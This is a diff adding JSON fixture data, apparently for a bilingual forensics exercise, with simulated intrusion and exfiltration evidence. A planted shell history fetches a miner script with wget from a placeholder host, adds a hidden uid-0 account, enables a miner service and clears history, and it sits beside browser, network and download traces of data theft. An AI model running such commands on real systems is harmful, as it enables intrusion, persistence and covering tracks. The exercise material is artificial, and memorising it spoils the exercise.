+  "ok_ip": "198.51.100.23",
+  "first_time": "03:10:01",
+  "try_span": 14,
+  "users": [
+   {
+    "name": "root",
+    "uid": "0",
+    "home": "/root",
+    "shell": "/bin/bash"
+   },
+   {
+    "name": "daemon",
+    "uid": "1",
+    "home": "/usr/sbin",
+    "shell": "/usr/sbin/nologin"
+   },
+   {
+    "name": "www-data",
+    "uid": "33",
+    "home": "/var/www",
+    "shell": "/usr/sbin/nologin"
+   },
+   {
+    "name": "deploy",
+    "uid": "1000",
+    "home": "/home/deploy",
+    "shell": "/bin/bash"
+   },
+   {
+    "name": "sysupd",
+    "uid": "0",
+    "home": "/var/lib/sysupd",
+    "shell": "/bin/bash"
+   }
+  ],
+  "service": [
+   {
+    "n": 1,
+    "text": "[Unit]"
+   },
+   {
+    "n": 2,
+    "text": "Description=System Update Helper"
+   },
+   {
+    "n": 3,
+    "text": "[Service]"
+   },
+   {
+    "n": 4,
+    "text": "ExecStart=/tmp/.x/miner.sh --pool 203.0.113.50:3333"
+   },
+   {
+    "n": 5,
+    "text": "Restart=always"
+   },
+   {
+    "n": 6,
+    "text": "[Install]"
+   },
+   {
+    "n": 7,
+    "text": "WantedBy=multi-user.target"
+   }
+  ],
+  "history": [
+   {
+    "n": 1,
+    "text": "ls -la"
+   },
+   {
+    "n": 2,
+    "text": "cd /tmp"
+   },
+   {
+    "n": 3,
+    "text": "mkdir .x && cd .x"
+   },
+   {
+    "n": 4,
+    "text": "wget http://203.0.113.50/k.sh -O miner.sh"
+   },
+   {
+    "n": 5,
+    "text": "chmod +x miner.sh"
+   },
+   {
+    "n": 6,
+    "text": "sudo useradd -o -u 0 -g 0 -M -d /var/lib/sysupd sysupd"
+   },
+   {
+    "n": 7,
+    "text": "sudo systemctl enable sysupdate.service"
+   },
+   {
+    "n": 8,
+    "text": "rm /tmp/.x/miner.sh"
+   },
+   {
+    "n": 9,
+    "text": "history -c"
+   }
+  ],
+  "log_mtime": "2025-01-02 03:20:00",
+  "zero": [
+   "root",
+   "sysupd"
+  ]
+ },
+ "u14": {
+  "visits": [
+   {
+    "n": 1,
+    "url": "https://mail.corp.example/inbox",
+    "raw": "13380252600000000",
+    "utc": "2025-01-02 00:50:00",
+    "how": {
+     "ko": "링크",
+     "en": "link"
+    }
+   },
+   {
+    "n": 2,
+    "url": "https://files.exfil-drop.example/upload",
+    "raw": "13380253190000000",
+    "utc": "2025-01-02 00:59:50",
+    "how": {
+     "ko": "주소창에 입력",
+     "en": "typed"
+    }
+   },
+   {
+    "n": 3,
+    "url": "https://www.example.org/how-to-delete-files-permanently",
+    "raw": "13380253300000000",
+    "utc": "2025-01-02 01:01:40",
+    "how": {
+     "ko": "링크",
+     "en": "link"
+    }
+   }
+  ],
+  "downloads": [
+   {
+    "n": 1,
+    "url": "https://tools.example.net/sdelete64.zip",
+    "path": "C:\\Users\\kim\\Downloads\\sdelete64.zip",
+    "raw": "13380253320000000",
+    "utc": "2025-01-02 01:02:00",
+    "bytes": 512000,
+    "state": 1,
+    "opened": 0
+   }
+  ],
+  "photo": {
+   "make": "samsung",
+   "model": "Galaxy S23",
+   "taken": "2025:01:02 09:41:00",
+   "lat": 37.5665,
+   "lon": 126.978
+  },
+  "firefox": [
+   {
+    "n": 1,
+    "url": "https://news.example.com/",
+    "raw": "1735700000000000",
+    "utc": "2025-01-01 02:53:20",
+    "how": {
+     "ko": "링크",
+     "en": "link"
+    }
+   },
+   {
+    "n": 2,
+    "url": "https://paste.example.net/raw/9f8e7d",
+    "raw": "1735703600000000",
+    "utc": "2025-01-01 03:53:20",
+    "how": {
+     "ko": "주소창에 입력",
+     "en": "typed"
+    }
+   }
+  ],
+  "trip": {
+   "make": "Google",
+   "model": "Pixel 8",
+   "taken": "2025:01:02 10:30:00",
+   "lat": 35.1796,
+   "lon": 129.0756
+  },
+  "shell": [
+   {
+    "n": 1,
+    "text": "ls"
+   },
+   {
+    "n": 2,
+    "text": "curl -O https://paste.example.net/raw/9f8e7d"
+   }
+  ]
+ },
+ "u15": {
+  "rows": [
+   {
+    "n": 1,
+    "utc": "2025-01-02 01:00:00",
+    "src": "10.20.0.15",
+    "dst": "10.20.0.1",
+    "way": {
+     "ko": "PC가 보냄",
+     "en": "sent by the PC"
+    },
+    "what": "DNS intranet.corp.example",
+    "body": 0,
+    "agent": ""
+   },
+   {
+    "n": 5,
+    "utc": "2025-01-02 01:00:30",
+    "src": "10.20.0.15",
+    "dst": "10.20.0.80",
+    "way": {
+     "ko": "PC가 보냄",
+     "en": "sent by the PC"
+    },
+    "what": "GET /wiki/weekly HTTP/1.1",
+    "body": 0,
+    "agent": "Mozilla/5.0"
+   },
+   {
+    "n": 6,
+    "utc": "2025-01-02 01:00:30",
+    "src": "10.20.0.80",
+    "dst": "10.20.0.15",
+    "way": {
+     "ko": "PC가 받음",
+     "en": "received by the PC"
+    },
+    "what": "HTTP/1.1 200 OK",
+    "body": 12,
+    "agent": ""
+   },
+   {
+    "n": 9,
+    "utc": "2025-01-02 01:10:00",
+    "src": "10.20.0.15",
+    "dst": "10.20.0.1",
+    "way": {
+     "ko": "PC가 보냄",
+     "en": "sent by the PC"
+    },
+    "what": "DNS files.exfil-drop.example",
+    "body": 0,
+    "agent": ""
+   },
+   {
+    "n": 13,
+    "utc": "2025-01-02 01:10:01",
+    "src": "10.20.0.15",
+    "dst": "203.0.113.9",
+    "way": {
+     "ko": "PC가 보냄",
+     "en": "sent by the PC"
+    },
+    "what": "GET /upload/design.zip HTTP/1.1",
+    "body": 0,
+    "agent": "curl/7.81.0"
+   },
+   {
+    "n": 14,
+    "utc": "2025-01-02 01:10:01",
+    "src": "203.0.113.9",
+    "dst": "10.20.0.15",
+    "way": {
+     "ko": "PC가 받음",
+     "en": "received by the PC"
+    },
+    "what": "HTTP/1.1 200 OK",
+    "body": 68,
+    "agent": ""
+   }
+  ],
+  "ask": {
+   "n": 13,
+   "utc": "2025-01-02 01:10:01",
+   "src": "10.20.0.15",
+   "dst": "203.0.113.9",
+   "way": {
+    "ko": "PC가 보냄",
+    "en": "sent by the PC"
+   },
+   "what": "GET /upload/design.zip HTTP/1.1",
+   "body": 0,
+   "agent": "curl/7.81.0"
+  },
+  "reply": {
+   "n": 14,
+   "utc": "2025-01-02 01:10:01",
+   "src": "203.0.113.9",
+   "dst": "10.20.0.15",
+   "way": {
+    "ko": "PC가 받음",
+    "en": "received by the PC"
+   },
+   "what": "HTTP/1.1 200 OK",
+   "body": 68,
+   "agent": ""
+  },
+  "dns": [
+   {
+    "n": 1,
+    "utc": "2025-01-02 01:00:00",
+    "src": "10.20.0.15",
+    "dst": "10.20.0.1",
+    "way": {
+     "ko": "PC가 보냄",
+     "en": "sent by the PC"
+    },
+    "what": "DNS intranet.corp.example",
+    "body": 0,
+    "agent": ""
+   },
+   {
+    "n": 9,
+    "utc": "2025-01-02 01:10:00",
+    "src": "10.20.0.15",
+    "dst": "10.20.0.1",
+    "way": {
+     "ko": "PC가 보냄",
+     "en": "sent by the PC"
+    },
+    "what": "DNS files.exfil-drop.example",
+    "body": 0,
+    "agent": ""
+   }
+  ],
+  "pair": [
+   {
+    "id": "usb",
+    "what": {
+     "ko": "USB에서 되살린 PDF",
+     "en": "The PDF recovered from the stick"
+    },
+    "size": 6157,
+    "start": "25 50 44 46",
+    "sha256": "a61a47e6656164597e343fabcacc91a012ad40530cbd6164e43836de103fae74"
+   },
+   {
+    "id": "net",
+    "what": {
+     "ko": "통신에서 받은 본문",
+     "en": "The body received over the network"
+    },
+    "size": 68,
+    "start": "50 4B 03 04",
+    "sha256": "7890943cdac899a13518cbfe972ac5bdddeee5517adea7567541a24b3b73fcd1"
+   }
+  ]
  }
 }
